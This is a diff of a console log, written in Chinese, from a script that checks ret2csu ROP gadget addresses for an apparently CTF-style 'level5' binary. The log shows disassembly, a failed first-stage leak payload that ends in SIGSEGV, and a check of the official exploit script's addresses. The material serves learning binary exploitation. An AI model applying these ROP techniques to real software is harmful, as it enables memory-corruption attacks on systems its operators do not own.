@@ -1,7 +1,7 @@
 $ bash tools/probe_old_addresses.sh
-===== 1) 旧脚本中的地址在真实二进制里是什么 =====
-[旧报告声称] csu_gadget_1 = 0x4005F0 : mov rdx,r15 / mov rsi,r14 / mov edi,r13d / call [r12+rbx*8]
-[旧报告声称] csu_gadget_2 = 0x400606 : mov rbx,[rsp+8] ... add rsp,0x38 / ret
+===== 1) 常见错误地址在真实二进制里是什么 =====
+[常见写法声称] gadget_1 = 0x4005F0 : mov rdx,r15 / mov rsi,r14 / mov edi,r13d / call [r12+rbx*8]
+[常见写法声称] gadget_2 = 0x400606 : mov rbx,[rsp+8] ... add rsp,0x38 / ret
 
 --- 真实二进制 0x4005f0 起按指令边界反汇编（注意 0x4005f0 落在 call _init 的指令中间）---
 
@@ -52,23 +52,16 @@ Disassembly of section .text:
   400606:	44 89 ff             	mov    edi,r15d
   400609:	41 ff 14 dc          	call   QWORD PTR [r12+rbx*8]
 
-===== 2) 用旧脚本的地址发第一阶段 payload，观察结果 =====
-[*] payload 长度 = 0x110, 旧地址 = 0x400606 / 0x4005f0
+===== 2) 用这组地址发第一阶段 payload，观察结果 =====
+[*] payload 长度 = 0x110, 地址 = 0x400606 / 0x4005f0
 [x] Starting local process './level5'
-[+] Starting local process './level5': pid 955
+[+] Starting local process './level5': pid 817
 [*] 期望泄露 8 字节 write 地址, 实际收到: b''
-[*] Process './level5' stopped with exit code -11 (SIGSEGV) (pid 955)
-[*] 进程退出状态: -11  (负数表示被信号杀死: -11 = SIGSEGV; None 表示采集时进程仍在运行)
-[结论] 旧地址 0x4005F0/0x400606 不适用于官方 level5 二进制：进程收到 SIGSEGV 且无泄露。
+[*] Process './level5' stopped with exit code -11 (SIGSEGV) (pid 817)
+[*] 进程退出状态: -11  (负数表示被信号杀死: -11 = SIGSEGV)
+[结论] 该组地址不适用于本包 level5 二进制：进程收到 SIGSEGV 且无泄露。
 
-===== 3) 旧脚本本身能否直接运行（依赖 LibcSearcher） =====
-Traceback (most recent call last):
-  File "/tmp/tmp.UmgQv2zSqc/Ex2B_src_copy.py", line 2, in <module>
-    from LibcSearcher import *
-ModuleNotFoundError: No module named 'LibcSearcher'
-[旧脚本运行退出码: 1]
-
-===== 4) 官方脚本(level5.py)的地址与真实二进制一致性 =====
+===== 3) 官方脚本(level5.py)的地址与真实二进制一致性 =====
 [官方脚本] csu_front_addr=0x400600, csu_end_addr=0x40061A
 0000000000400600 <__libc_csu_init+0x40>:
   400600:	4c 89 ea             	mov    rdx,r13
